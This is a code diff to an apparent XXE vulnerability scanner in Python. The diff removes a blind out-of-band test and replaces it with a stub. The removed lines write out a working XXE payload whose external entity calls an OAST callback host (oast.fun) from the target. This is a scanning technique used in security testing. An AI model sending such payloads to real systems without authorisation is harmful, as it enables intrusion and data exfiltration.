@@ -3,7 +3,6 @@ import base64
 import re
 from urllib.parse import urljoin, urlparse
 from utils.helpers import VulnSeverity
-from scanner.oast_detector import OASTDetector
 
 
 class XXEScanner:
@@ -53,30 +52,8 @@ class XXEScanner:
             pass
 
     def _test_blind_oob(self, findings, url):
-        try:
-            oast = OASTDetector()
-            callbacks = oast.generate_callback_url()
-            callback = callbacks.get('http', 'http://oast.fun')
-            blind_payload = f'''<?xml version="1.0"?>
-<!DOCTYPE foo [
-  <!ENTITY % xxe SYSTEM "{callback}/oob">
-  %xxe;
-]>
-<root>test</root>'''
-            oast.start_async_poll(poll_delay=5, interval=3)
-            resp = self._try_xml_post(url, blind_payload)
-            oast_results = oast.get_async_results(timeout=20)
-            if oast_results:
-                self._add_finding(findings,
-                    type='XXE (Blind OOB)',
-                    severity=VulnSeverity.CRITICAL,
-                    url=url,
-                    description='Blind XXE with out-of-band exfiltration via OAST callback',
-                    evidence=f'OOB callback received from {callback}/oob. Blind XXE confirmed via OAST.',
-                    methodology_tags=['XXE', 'blind', 'OOB', 'oast'])
-            oast.cleanup()
-        except:
-            pass
+        # OAST features removed pending proper interactsh implementation.
+        pass
 
     def _test_xinclude(self, findings, url):
         payload = '''<?xml version="1.0"?>
